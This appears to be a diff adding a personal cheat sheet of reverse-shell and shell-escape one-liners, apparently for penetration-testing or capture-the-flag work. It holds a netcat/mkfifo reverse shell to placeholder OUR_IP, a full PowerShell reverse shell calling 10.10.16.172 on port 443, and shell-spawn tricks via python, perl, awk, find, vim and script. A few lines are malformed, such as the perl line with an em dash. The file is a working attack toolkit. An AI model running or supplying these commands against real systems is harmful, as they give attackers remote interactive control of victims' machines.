@@ -1,0 +1,16 @@
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc -l OUR_IP OUR_PORT > /tmp/f
+
+reverse shell widnows : 
+
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.16.172',443);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+
+python -c 'import pty; pty.spawn("/bin/sh")'
+/bin/sh -i
+perl —e 'exec "/bin/sh";'
+ruby: exec "/bin/sh"
+Lua: os.execute('/bin/sh')
+awk 'BEGIN {system("/bin/sh")}'
+find / -name nameoffile 'exec /bin/awk 'BEGIN {system("/bin/sh")}' \;
+find . -exec /bin/sh \; -quit
+vim -c ':!/bin/sh'
+/usr/bin/script -qc /bin/bash /dev/null
